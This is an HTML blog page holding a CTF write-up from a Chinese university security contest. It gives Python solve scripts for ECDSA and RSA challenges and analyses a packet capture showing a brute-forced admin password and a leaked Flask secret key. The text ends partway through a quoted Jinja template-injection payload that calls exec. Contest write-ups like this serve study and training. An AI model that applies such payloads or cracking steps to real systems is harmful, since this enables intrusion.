@@ -1,0 +1,744 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="dark" data-overlayscrollbars-initialize>
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+
+
+    
+    <title>第十九届全国大学生信息安全竞赛（创新实践能力赛）暨第三届“长城杯”网数智安全大赛（防护赛）初赛 Write Up - Sunny个人小记 - 我的生活·语文·课堂·技术手记</title>
+
+    
+      <!-- Open Graph Start -->
+      <meta property="og:site_name" content="Sunny个人小记 - 我的生活·语文·课堂·技术手记" />
+      <meta property="og:type" content="article" />
+      <meta property="og:title" content="第十九届全国大学生信息安全竞赛（创新实践能力赛）暨第三届“长城杯”网数智安全大赛（防护赛）初赛 Write Up" />
+      <meta property="og:url" content="https://sunnyhmz.top/archives/great-wall-cup-preliminary-writeup" />
+      <meta
+        property="og:description"
+        content="本文记录了长城杯初赛中密码学、流量分析和AI安全的解题过程：通过私钥推导与模数分解破解密码题，利用流量追踪提取后门信息，并借助高斯混合模型生成伪造交易数据，最终成功获取flag。"
+      />
+      <meta property="og:image" content="/upload/great-wall-cup-preliminary-writeup-poster.png" />
+
+      
+      
+      <meta name="twitter:url" content="https://sunnyhmz.top/archives/great-wall-cup-preliminary-writeup" />
+      
+      
+      <!-- Open Graph End -->
+    
+
+
+  
+
+    <script>
+      var walker = {
+        colorSchemeSettings: {"default":"system","default_light":"light","default_dark":"dark","enable_change":true,"switcher_type":"icon","enable_view_transition_api":true},
+        activeColorScheme: "system",
+      };
+    </script>
+
+
+    <style>.main{max-width:var(--content-width,1200px);margin:0 auto}</style>
+
+    <noscript>
+      <style>body{display:block!important}</style>
+    </noscript>
+    <script type="module" crossorigin src="/themes/theme-walker/assets/post-Btr-354v.js" integrity="sha384-gunEFduwRE9NHcVBz9XDKiD57QLc7zlD3W3pHmMB39A6OnxOUKYamqurM8Ff7wg5"></script>
+    <link rel="modulepreload" crossorigin href="/themes/theme-walker/assets/vendor~archives~author~categories~category~index~layout~links~moment~moments~page-links~pag~j5c6g8j9-BSbNiyVo.js" integrity="sha384-TII/CTHqjQm3FS/YIfGp0LdrZrCZNCNDK8/1If7DaIP7W/iawIXzt35ywFn8nJiK">
+    <link rel="modulepreload" crossorigin href="/themes/theme-walker/assets/main-jf00-yzT.js" integrity="sha384-aweH0iSSsY6AHLbhoD+Dek/OlUNZOzUY4OPwWDXn0KCcBB0OJUwIBH6B51Pmt4x9">
+    <link rel="modulepreload" crossorigin href="/themes/theme-walker/assets/UpvoteButton-CBfwlPme.js" integrity="sha384-+goD8AJitqZ87trJtFO+Dern0y36hU0buz/JB6uvNmPFppSsaIRtZV7XGc5kATUN">
+    <link rel="modulepreload" crossorigin href="/themes/theme-walker/assets/vendor~moment~moments~post-CBP9njhz.js" integrity="sha384-7IldErpD06LsjIqitnZps1oQoNa/zD5snBuGVuzD+ha2jxNzYRjvLaAW2pqmDqsa">
+    <link rel="modulepreload" crossorigin href="/themes/theme-walker/assets/UrlShareModal-KIdwluSN.js" integrity="sha384-3WXB56Y4E2i85y4k5zOOCbzcgpcFHQw298phdKXufhVst8N72yjGI51iQGSHM5lF">
+    <link rel="modulepreload" crossorigin href="/themes/theme-walker/assets/EditButton-C5AKv5YN.js" integrity="sha384-zh06j8R4WNkcMfYBE9feMMG8USmMDulr5sNYwt0s9/YaIy9FLF8hnuKVyRaAjxr+">
+    <link rel="modulepreload" crossorigin href="/themes/theme-walker/assets/vendor~post-vfHx7yyr.js" integrity="sha384-DgsSRBOKip3xJQ9nF2BVxTN/L8g8HYJ2H18K3jciLXTP1fe5TfulANwfyOvfPOmW">
+    <link rel="stylesheet" crossorigin href="/themes/theme-walker/assets/vendor~archives~author~categories~category~index~layout~links~moment~moments~page-links~pag~j5c6g8j9-BM2YCORb.css" integrity="sha384-XsNyJrUPsk0MMtCVP5pwznbjLqCnnzp7TwefspqyUGsPNR/B7JlxnvP2lQXj+pNL">
+    <link rel="stylesheet" crossorigin href="/themes/theme-walker/assets/main-Yk7bGdlo.css" integrity="sha384-o3FsRLIj5NPAmOzfkTvO9naJjZPGUQ47klhh63h27Y81wfwJ1yCqKHCrj8pjjiro">
+    <link rel="stylesheet" crossorigin href="/themes/theme-walker/assets/prose-By2bIuUr.css" integrity="sha384-VjQs3VRB7IGoEVnX5KjKHeIx3QOZvsHlW0w6nJ835SeoE0YTVoDoYlOmLIHZ0bUt">
+  <meta content="Halo 2.27.4" name="generator"/><meta name="description" content="本文记录了长城杯初赛中密码学、流量分析和AI安全的解题过程：通过私钥推导与模数分解破解密码题，利用流量追踪提取后门信息，并借助高斯混合模型生成伪造交易数据，最终成功获取flag。"/><!-- PluginSearchWidget start -->
+<script src="/plugins/PluginSearchWidget/assets/static/search-widget.iife.js?version=1.8.0" defer></script>
+<link rel="stylesheet" href="/plugins/PluginSearchWidget/assets/static/style.css?version=1.8.0" />
+<!-- PluginSearchWidget end -->
+<!-- plugin-shiki start -->
+<script type="module" src="/plugins/shiki/assets/static/shiki-code.js?version=1.5.2"></script>
+<!-- plugin-shiki end -->
+<!-- PluginLightGallery start -->
+<link href="/plugins/PluginLightGallery/assets/static/css/lightgallery.min.css" rel="stylesheet" />
+<script defer src="/plugins/PluginLightGallery/assets/static/js/lightgallery.min.js"></script>
+<!-- PluginLightGallery zoom plugin -->
+<script defer src="/plugins/PluginLightGallery/assets/static/js/plugins/zoom/lg-zoom.min.js"></script>
+<script type="text/javascript">
+    document.addEventListener("DOMContentLoaded", function () {
+       document.querySelectorAll(`#post-content img`)?.forEach(function (node) {
+  if (node) {
+    node.dataset.src = node.src;
+  }
+
+  const galleries = document.querySelectorAll(`#post-content`);
+
+  if (galleries.length > 0) {
+    galleries.forEach(function (node) {
+      lightGallery(node, {
+          selector: "img",
+      });
+    });
+  }
+});
+
+    });
+</script>
+<!-- PluginLightGallery end -->
+<!-- plugin-editor-hyperlink-card start -->
+<script src="/plugins/editor-hyperlink-card/assets/static/index.iife.js?version=1.9.2"></script>
+<link rel="stylesheet" href="/plugins/editor-hyperlink-card/assets/static/index.css?version=1.9.2" />
+<!-- plugin-editor-hyperlink-card end -->
+<!-- plugin-katex start -->
+<link rel="stylesheet" href="/plugins/plugin-katex/assets/static/katex.min.css?version=3.0.0" />
+<!-- plugin-katex end -->
+<script class="pjax">var contactFormTracking = [];</script><script defer src="/contact-form/embed.js"></script>
+<script class="pjax">
+    var autoContactFrom = []
+</script>
+<!-- restricted-reading start -->
+<script src="/plugins/restricted-reading/assets/static/content-restrict-widget.iife.js?version=1.9.4"></script>
+<link rel="stylesheet" href="/plugins/restricted-reading/assets/static/var.css?version=1.9.4" />
+<!-- restricted-reading end -->
+<meta property="og:image" content="https://sunnyhmz.top/upload/great-wall-cup-preliminary-writeup-poster.png"/><meta property="og:type" content="article"/><meta property="article:published_time" content="2025-12-28T09:33:26.173922456Z"/><meta property="article:modified_time" content="2026-03-04T05:01:04.946634991Z"/><meta property="og:title" content="第十九届全国大学生信息安全竞赛（创新实践能力赛）暨第三届“长城杯”网数智安全大赛（防护赛）初赛 Write Up"/><meta property="og:description" content="本文记录了长城杯初赛中密码学、流量分析和AI安全的解题过程：通过私钥推导与模数分解破解密码题，利用流量追踪提取后门信息，并借助高斯混合模型生成伪造交易数据，最终成功获取flag。"/><meta property="article:author" content="https://sunnyhmz.top/authors/sunny"/><meta content="summary" name="twitter:card"/><meta content="https://sunnyhmz.top/authors/sunny" name="twitter:creator"/><meta content="第十九届全国大学生信息安全竞赛（创新实践能力赛）暨第三届“长城杯”网数智安全大赛（防护赛）初赛 Write Up" name="twitter:title"/><meta content="本文记录了长城杯初赛中密码学、流量分析和AI安全的解题过程：通过私钥推导与模数分解破解密码题，利用流量追踪提取后门信息，并借助高斯混合模型生成伪造交易数据，最终成功获取flag。" name="twitter:description"/><meta content="https://sunnyhmz.top/upload/great-wall-cup-preliminary-writeup-poster.png" name="twitter:image"/><script type="application/ld+json">{"@context":"https://schema.org","@type":"Article","author":{"@type":"Person","image":{"@type":"ImageObject","height":null,"url":"https://sunnyhmz.top/upload/b538ae4a-7e39-47c0-8a37-2a7693e92395.png","width":null},"name":"好名字","sameAs":null,"url":"https://sunnyhmz.top/authors/sunny"},"dateModified":"2026-03-04T05:01:04.946634991Z","datePublished":"2025-12-28T09:33:26.173922456Z","description":"本文记录了长城杯初赛中密码学、流量分析和AI安全的解题过程：通过私钥推导与模数分解破解密码题，利用流量追踪提取后门信息，并借助高斯混合模型生成伪造交易数据，最终成功获取flag。","headline":"第十九届全国大学生信息安全竞赛（创新实践能力赛）暨第三届“长城杯”网数智安全大赛（防护赛）初赛 Write Up","image":{"@type":"ImageObject","height":630,"url":"https://sunnyhmz.top/upload/great-wall-cup-preliminary-writeup-poster.png","width":1200},"keywords":null,"mainEntityOfPage":"https://sunnyhmz.top/archives/great-wall-cup-preliminary-writeup","name":null,"publisher":{"@type":"Person","logo":{"@type":"ImageObject","height":null,"url":"https://sunnyhmz.top/upload/icon.png","width":null},"name":"Sunny个人小记 - 我的生活·语文·课堂·技术手记","url":"https://sunnyhmz.top"},"sameAs":null,"url":"https://sunnyhmz.top/archives/great-wall-cup-preliminary-writeup"}</script><link rel="canonical" href="https://sunnyhmz.top/archives/great-wall-cup-preliminary-writeup"/><link rel="icon" href="/upload/icon.png"/>
+<script async defer src="/halo-tracker.js" data-group="content.halo.run" data-plural="posts" data-name="019b644e-0934-70be-9e56-72ad0c1ec762"></script>
+</head>
+  <body
+    x-data="app"
+    class="hidden"
+    data-overlayscrollbars-initialize
+    style="--content-width: 1200px"
+  >
+    <div class="fixed left-0 right-0 top-0 z-50 flex items-center bg-base-100 p-4 shadow-sm lg:hidden">
+  <i class="animated fadeIn i-ri-menu-2-line inline-block cursor-pointer text-2xl" @click="openMenu()"> </i>
+  <a href="https://sunnyhmz.top">
+    <img
+      class="animated fadeIn avatar mx-4 mt-0 size-9 rounded-lg"
+      src="/upload/icon.png"
+      alt="Sunny个人小记 - 我的生活·语文·课堂·技术手记"
+      width="36"
+      height="36" sizes="(max-width: 640px) 94vw, (max-width: 768px) 92vw, (max-width: 1024px) 88vw, min(800px, 85vw)" srcset="/upload/icon.png?width=400 400w, /upload/icon.png?width=1200 1200w, /upload/icon.png?width=800 800w, /upload/icon.png?width=1600 1600w"
+    />
+  </a>
+  <h1
+    class="animated fadeIn mt-0 text-xl font-extrabold"
+    style="animation-delay: 0.1s"
+  > Sunny个人小记</h1>
+  <!-- https://github.com/halo-sigs/plugin-search-widget -->
+  <div class="flex flex-1 items-center justify-end gap-4">
+    <a
+      class="animated fadeIn i-ri-search-line inline-block cursor-pointer text-xl text-base-content/60 hover:text-base-content"
+      href="javascript:SearchWidget.open()"
+    ></a>
+
+    <color-scheme-switcher
+      class="inline-flex [&>*>i]:text-xl"
+      type="icon"
+    ></color-scheme-switcher>
+  </div>
+</div>
+
+    
+  
+
+  <div id="app" class="main flex flex-col px-4 lg:flex-row">
+    <div id="sidebar" class="sidebar-wrapper lg:static lg:w-1/4">
+  <div class="top-0 lg:sticky">
+    <div class="sidebar-content">
+      <div class="static left-0 right-0 top-0 z-50 hidden items-center p-4 px-0 lg:block">
+        <div class="flex items-center justify-between">
+          
+
+          <div
+            class="inline-flex items-center gap-4 justify-between !flex w-full"
+          >
+            <color-scheme-switcher
+              class="mt-4 inline-flex [&>*>i]:text-2xl"
+              type="icon"
+            ></color-scheme-switcher>
+
+            <!-- https://github.com/halo-sigs/plugin-search-widget -->
+            <a
+              class="animated fadeIn i-ri-search-line mt-4 inline-block cursor-pointer text-2xl text-base-content/60 hover:text-base-content"
+              href="javascript:SearchWidget.open()"
+            ></a>
+          </div>
+        </div>
+        <div class="group relative mt-32 inline-block">
+          <a href="https://sunnyhmz.top">
+            <img
+              class="animated fadeIn avatar mx-0 size-24 rounded-lg"
+              src="/upload/icon.png"
+              alt="Sunny个人小记 - 我的生活·语文·课堂·技术手记"
+              width="96"
+              height="96" sizes="(max-width: 640px) 94vw, (max-width: 768px) 92vw, (max-width: 1024px) 88vw, min(800px, 85vw)" srcset="/upload/icon.png?width=400 400w, /upload/icon.png?width=1200 1200w, /upload/icon.png?width=800 800w, /upload/icon.png?width=1600 1600w"
+            />
+          </a>
+
+          
+            <user-login
+              class="absolute inline-block -bottom-1 -right-2"
+            ></user-login>
+          
+        </div>
+        <h1
+          class="animated fadeIn mt-8 text-4xl font-extrabold"
+          style="animation-delay: 0.1s"
+        > Sunny个人小记</h1>
+      </div>
+      
+      
+      <div class="animated fadeIn" style="animation-delay: 0.4s">
+        <p class="my-4 hidden font-light text-base-content/80 lg:block">文章目录</p>
+        <div class="toc-container hidden lg:block"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="menu-container" :class="{ 'open' : menuVisible }">
+  <i
+    class="animated fadeIn close-menu-btn i-ri-arrow-left-line inline-block cursor-pointer text-2xl"
+    @click="closeMenu()"
+  ></i>
+
+  <div class="w-full" :class="{ 'animated fadeIn' : menuVisible}">
+    <ul x-data="menu" id="menu-container" class="w-full space-y-6">
+  
+</ul>
+  </div>
+</div>
+<div class="mask" :class="{ 'open' : menuVisible}" @click="closeMenu()"></div>
+    <div
+      class="content-wrapper post-detail animated fadeIn pt-32 lg:w-3/4 lg:p-8"
+      :class="{ 'is-second' : menuVisible }"
+      x-data="{shareModal:false,donateModal:false}"
+    >
+      <div class="flex flex-wrap items-center justify-between gap-2">
+        <h1 class="break-all text-3xl font-bold">第十九届全国大学生信息安全竞赛（创新实践能力赛）暨第三届“长城杯”网数智安全大赛（防护赛）初赛 Write Up</h1>
+        <edit-button
+          current-user="anonymousUser"
+          permission="system:posts:manage"
+          href="/console/posts/editor?name=019b644e-0934-70be-9e56-72ad0c1ec762&amp;returnToView=true"
+        />
+      </div>
+
+      <div class="my-4 flex flex-wrap items-center justify-between lg:my-8">
+        <div class="flex gap-4">
+          <div class="inline-flex items-center gap-1.5">
+            <div class="i-ri-archive-2-line text-base-content/50"></div>
+            <a
+              class="text-sm font-light text-base-content/50 hover:text-base-content"
+              href="/categories/tech-blog"
+              title="技术博客"
+            >技术博客</a>
+          </div>
+          <div class="inline-flex items-center gap-1.5">
+            <div class="i-ri-eye-line text-base-content/50"></div>
+            <span class="text-sm font-light text-base-content/50">145</span>
+          </div>
+          
+        </div>
+        <div>
+          <div
+            class="text-sm font-light text-base-content/50"
+            title="2025-12-28T09:33:26.173922456Z"
+          >2025-12-28</div>
+        </div>
+      </div>
+
+      <img
+        class="post-feature-image mx-auto my-4 w-full rounded-lg"
+        src="/upload/great-wall-cup-preliminary-writeup-poster.png"
+        alt="第十九届全国大学生信息安全竞赛（创新实践能力赛）暨第三届“长城杯”网数智安全大赛（防护赛）初赛 Write Up"
+        srcset="/upload/great-wall-cup-preliminary-writeup-poster.png?width=400 400w,
+                    /upload/great-wall-cup-preliminary-writeup-poster.png?width=800 800w,
+                    /upload/great-wall-cup-preliminary-writeup-poster.png?width=1200 1200w,
+                    /upload/great-wall-cup-preliminary-writeup-poster.png?width=1600 1600w"
+        sizes="(max-width: 1600px) 100vw, 1600px"
+      />
+
+      <div
+        class="break-all py-4 markdown-body"
+        id="post-content"
+      ><style class="pjax" data-pjax>
+pre:has(code) {
+    filter: blur(10px) !important;
+    padding: 1rem !important;
+}
+</style><p style=""><strong>队伍名称：</strong>VMw@r3</p><p style=""><strong>学校/单位名称：</strong>暨南大学</p><p style=""><strong>总分：</strong>631</p><p style=""><strong>理论知识总分：</strong>230</p><p style=""><strong>排名：</strong>923</p><h1 style="" id="%E5%AF%86%E7%A0%81%E5%AD%A6">密码学</h1><h2 style="" id="ecdsa">ECDSA</h2><shiki-code variant="simple" light-theme="github-light" dark-theme="github-dark" font-size="0.875em"><pre><code class="language-python"># 源码第 9-11 行
+digest_int = int.from_bytes(sha512(b"Welcome to this challenge!").digest(), "big")
+curve_order = NIST521p.order
+priv_int = digest_int % curve_order</code></pre></shiki-code><p style="">私钥<code>priv_int</code>并不是随机生成的，而是由固定字符串<code>"Welcome to this challenge!"</code>经过<code>SHA-512</code>哈希计算得到的。这意味着私钥是固定的、已知的。</p><p style="">exp：</p><shiki-code variant="simple" light-theme="github-light" dark-theme="github-dark" font-size="0.875em"><pre><code class="language-python">import hashlib
+from ecdsa import NIST521p
+
+# --- 第一步：计算私钥 ---
+# 1. 准备题目中的种子字符串
+seed = b"Welcome to this challenge!"
+
+# 2. 计算 SHA-512 哈希
+digest_val = hashlib.sha512(seed).digest()
+
+# 3. 转换为整数
+digest_int = int.from_bytes(digest_val, "big")
+
+# 4. 获取 NIST521p 曲线的阶 (Order)
+curve_order = NIST521p.order
+
+# 5. 取模得到私钥 (d)
+priv_int = digest_int % curve_order
+
+print(f"[+] 算出私钥 (十进制): {priv_int}")
+
+# --- 第二步：生成 Flag ---
+# 题目要求：flag{私钥的MD5值}
+# 通常情况下，指的是私钥的“十进制字符串”的 MD5
+priv_str = str(priv_int) 
+flag_content = hashlib.md5(priv_str.encode()).hexdigest()
+
+print(f"[+] 最终 Flag: flag{{{flag_content}}}")</code></pre></shiki-code><figure data-content-type="image" data-position="left" style="display: flex; flex-direction: column; align-items: start"><img src="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE1.png" alt="长城杯初赛 Write Up图1.png" width="2025px" data-position="left" sizes="(max-width: 640px) 94vw, (max-width: 768px) 92vw, (max-width: 1024px) 88vw, min(800px, 85vw)" srcset="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE1.png?width=400 400w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE1.png?width=1200 1200w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE1.png?width=800 800w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE1.png?width=1600 1600w"></figure><p style="">FLAG：flag{581bdf717b780c3cd8282e5a4d50f3a0}</p><h2 style="" id="rsa_nestingdoll">RSA_NestingDoll</h2><shiki-code variant="simple" light-theme="github-light" dark-theme="github-dark" font-size="0.875em"><pre><code class="language-python">import gmpy2
+import sys
+from Crypto.Util.number import long_to_bytes
+
+# 设置递归深度，防止递归分解时报错
+sys.setrecursionlimit(2000)
+
+# ================= 题目数据 =================
+n1 = 16141229822582999941795528434053604024130834376743380417543848154510567941426284503974843508505293632858944676904777719167211264225017879544879766461905421764911145115313698529148118556481569662427943129906246669392285465962009760415398277861235401144473728421924300182818519451863668543279964773812681294700932779276119980976088388578080667457572761731749115242478798767995746571783659904107470270861418250270529189065684265364754871076595202944616294213418165898411332609375456093386942710433731450591144173543437880652898520275020008888364820928962186107055633582315448537508963579549702813766809204496344017389879
+n = 484831124108275939341366810506193994531550055695853253298115538101629337644848848341479419438032232339003236906071864005366050185096955712484824249228197577223248353640366078747360090084446361275032026781246854700074896711976487694783856878403247312312487197243272330518861346981470353394149785086635163868023866817552387681890963052199983782800993485245670437818180617561464964987316161927118605512017355921555464359512280368738197370963036482455976503266489446554327046948670215814974461717020804892983665655107351050779151227099827044949961517305345415735355361979690945791766389892262659146088374064423340675969505766640604405056526597458482705651442368165084488267428304515239897907407899916127394598273176618290300112450670040922567688605072749116061905175316975711341960774150260004939250949738836358264952590189482518415728072191137713935386026127881564386427069721229262845412925923228235712893710368875996153516581760868562584742909664286792076869106489090142359608727406720798822550560161176676501888507397207863998129261472631954482761264406483807145805232317147769145985955267206369675711834485845321043623959730914679051434102698588945009836642922614296598336035078421463808774940679339890140690147375340294139027290793
+c = 657984921229942454933933403447729006306657607710326864301226455143743298424203173231485254106370042482797921667656700155904329772383820736458855765136793243316671212869426397954684784861721375098512569633961083815312918123032774700110069081262242921985864796328969423527821139281310369981972743866271594590344539579191695406770264993187783060116166611986577690957583312376226071223036478908520539670631359415937784254986105845218988574365136837803183282535335170744088822352494742132919629693849729766426397683869482842748401000853783134170305075124230522253670782186531697976487673160305610021244587265868919495629
+e = 65537
+
+# ================= 1. 准备素数表 (关键修正) =================
+print("[*] Generating prime sieve...")
+# 题目中 factor = getPrime(20)，最大可能到 2^20 (约104万)
+# 必须覆盖这个范围，否则找不到因子！
+limit = 1050000 
+primes = []
+is_prime = [True] * (limit + 1)
+for i in range(2, limit + 1):
+    if is_prime[i]:
+        primes.append(i)
+        for j in range(i * i, limit + 1, i):
+            is_prime[j] = False
+print(f"[*] Found {len(primes)} primes up to {limit}.")
+
+# ================= 2. 稳健的 Pollard p-1 分解 =================
+def find_factor_pollard_p1_robust(N, primes_list):
+    """
+    尝试从复合数 N 中分离出一个因子。
+    使用 n1 作为预乘指数，然后批量乘以小素数。
+    如果批量导致 GCD=N，则进行回溯和逐个检查。
+    """
+    if gmpy2.is_prime(N):
+        return N
+        
+    print(f"[*] Attempting to factor modulus of size {N.bit_length()} bits...")
+    
+    # 核心：利用 p-1 包含 n1 的因子的特性
+    # 先计算 base = 2^n1 mod N
+    g = gmpy2.powmod(2, n1, N)
+    
+    # 如果一开始就是 1，说明 n1 已经足够分解它了（不太可能，但如果是，说明 n1 是 lcm 的倍数）
+    d_initial = gmpy2.gcd(g - 1, N)
+    if 1 &lt; d_initial &lt; N:
+        return d_initial
+    if d_initial == N:
+        # 极端情况：n1 直接让所有因子都变为 1
+        # 这时候需要减小指数，比如不用 n1，从 2 开始慢慢乘
+        print("[!] n1 is too strong initially. Restarting with base 2.")
+        g = 2
+    
+    block_size = 200 # 批量处理大小
+    
+    for i in range(0, len(primes_list), block_size):
+        chunk = primes_list[i : i + block_size]
+        
+        # 计算当前批次的乘积指数
+        E_chunk = 1
+        for p in chunk:
+            E_chunk *= p
+            
+        # 尝试应用这个批次
+        new_g = gmpy2.powmod(g, E_chunk, N)
+        d = gmpy2.gcd(new_g - 1, N)
+        
+        if d == 1:
+            # 还没找到，继续累积
+            g = new_g
+            if i % 10000 == 0 and i &gt; 0:
+                print(f"    Processed {i} primes...")
+                
+        elif 1 &lt; d &lt; N:
+            # 成功找到因子！
+            print(f"[+] Found factor! {d}")
+            return d
+            
+        elif d == N:
+            # 碰撞！这一批次太猛了，导致 g 变成了 1 (mod 所有因子)
+            # 我们需要回退到 g (上一轮的状态)，然后在这个 chunk 里逐个乘
+            print(f"[!] Collision detected at chunk {i}. Drilling down single primes...")
+            
+            # 使用旧的 g 逐个尝试
+            temp_g = g
+            for single_p in chunk:
+                temp_g = gmpy2.powmod(temp_g, single_p, N)
+                d_single = gmpy2.gcd(temp_g - 1, N)
+                if 1 &lt; d_single &lt; N:
+                    print(f"[+] Found factor during drill-down: {d_single}")
+                    return d_single
+            
+            # 如果跑完了还是 N (理论上不应该，除非上一步状态已经坏了)，则无法挽救
+            print("[-] Drill down failed. This shouldn't happen if math holds.")
+            return N
+            
+    return N # 没找到
+
+# 主循环分解逻辑
+factors_found = []
+composites = [n]
+
+while composites:
+    curr_n = composites.pop(0)
+    
+    # 尝试分解 curr_n
+    factor = find_factor_pollard_p1_robust(curr_n, primes)
+    
+    if factor == curr_n:
+        # 分解失败或它是素数
+        if gmpy2.is_prime(curr_n):
+            print(f"[+] Identified prime factor: {curr_n}")
+            factors_found.append(curr_n)
+        else:
+            print(f"[-] Failed to decompose composite: {curr_n}")
+            # 如果这里失败了，说明素数表还不够大，或者结构特殊
+            # 对于这道题，1050000 limit 绝对够了
+            break
+    else:
+        # 成功分解，将两个因子放回队列继续处理
+        print(f"[+] Split successful. Adding parts to queue.")
+        composites.append(factor)
+        composites.append(curr_n // factor)
+        
+    # 如果我们已经找到了 4 个因子，检查是否都是素数
+    if len(factors_found) + len(composites) == 4 and all(gmpy2.is_prime(x) for x in composites):
+        factors_found.extend(composites)
+        break
+
+print(f"\n[*] Total prime factors found: {len(factors_found)}")
+
+# ================= 3. 还原内层模数因子并解密 =================
+if len(factors_found) == 4:
+    print("[*] Recovering inner factors (p1, q1, r1, s1)...")
+    factors_n1 = []
+    
+    for p_outer in factors_found:
+        # p1 = GCD(p - 1, n1)
+        p1 = gmpy2.gcd(p_outer - 1, n1)
+        if p1 &gt; 1:
+            factors_n1.append(p1)
+        else:
+            print(f"[-] Error recovering p1 from {p_outer}")
+
+    if len(factors_n1) == 4:
+        print("[+] All inner factors recovered.")
+        # 计算 Phi(n1)
+        phi = 1
+        for p in factors_n1:
+            phi *= (p - 1)
+          
+        
+        # 计算私钥 d
+        try:
+            d = gmpy2.invert(e, phi)
+            # 解密
+            m = gmpy2.powmod(c, d, n1)
+            flag_padded = long_to_bytes(m)
+            
+            print("\n" + "="*30)
+            print("[+] Decrypted Message:")
+            print(flag_padded)
+            try:
+                print("[+] Flag:", flag_padded.decode())
+            except:
+                pass
+            print("="*30)
+        except Exception as err:
+            print(f"[-] Error during decryption: {err}")
+    else:
+        print("[-] Could not recover all 4 inner factors.")
+else:
+    print("[-] Need exactly 4 factors of n to proceed.")</code></pre></shiki-code><p style="">flag{fak3_r5a_0f_euler_ph1_of_RSA_040a2d35}</p><h1 style="" id="%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90">流量分析</h1><h2 style="" id="snakebackdoor-1">SnakeBackdoor-1</h2><p style="">可以看到流量包从No.26042到No.28201一直在爆破密码。根据No.28402发生重定向到/admin/panel可知No.28397最后一次爆破成功，后台密码为zxcvbnm123</p><figure data-content-type="image" data-position="left" style="display: flex; flex-direction: column; align-items: start"><img src="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE2.png" alt="长城杯初赛 Write Up图2.png" width="2025px" data-position="left" sizes="(max-width: 640px) 94vw, (max-width: 768px) 92vw, (max-width: 1024px) 88vw, min(800px, 85vw)" srcset="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE2.png?width=400 400w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE2.png?width=1200 1200w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE2.png?width=800 800w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE2.png?width=1600 1600w"></figure><p style="">FLAG：flag{zxcvbnm123}</p><h2 style="" id="snakebackdoor-2">SnakeBackdoor-2</h2><h3 style="" id="%E8%BF%87%E6%BB%A4%E5%99%A8%E7%AD%9B%E9%80%89">过滤器筛选</h3><p style=""><strong>http contains "SECRET_KEY"</strong> 找到唯一包体，追踪http流，查找SECRET_KEY，在一堆html中找到SECRET_KEY的值：'SECRET_KEY': 'c6242af0-6891-4510-8432-e1cdf051</p><figure data-content-type="image" data-position="left" style="display: flex; flex-direction: column; align-items: start"><img src="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE3.png" alt="长城杯初赛 Write Up图3.png" width="100%" height="auto" data-position="left" sizes="(max-width: 640px) 94vw, (max-width: 768px) 92vw, (max-width: 1024px) 88vw, min(800px, 85vw)" srcset="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE3.png?width=400 400w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE3.png?width=1200 1200w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE3.png?width=800 800w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE3.png?width=1600 1600w"></figure><h2 style="" id="snakebackdoor-3">SnakeBackdoor-3</h2><p style="">往下找到一个可疑Payload</p><figure data-content-type="image" data-position="left" style="display: flex; flex-direction: column; align-items: start"><img src="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE4.png" alt="长城杯初赛 Write Up图4.png" width="2559px" data-position="left" sizes="(max-width: 640px) 94vw, (max-width: 768px) 92vw, (max-width: 1024px) 88vw, min(800px, 85vw)" srcset="/upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE4.png?width=400 400w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE4.png?width=1200 1200w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE4.png?width=800 800w, /upload/%E9%95%BF%E5%9F%8E%E6%9D%AF%E5%88%9D%E8%B5%9B%20Write%20Up%E5%9B%BE4.png?width=1600 1600w"></figure><shiki-code variant="simple" light-theme="github-light" dark-theme="github-dark" font-size="0.875em"><pre><code class="language-php">{{url_for.__globals__['__builtins__']['exec']("import base64; 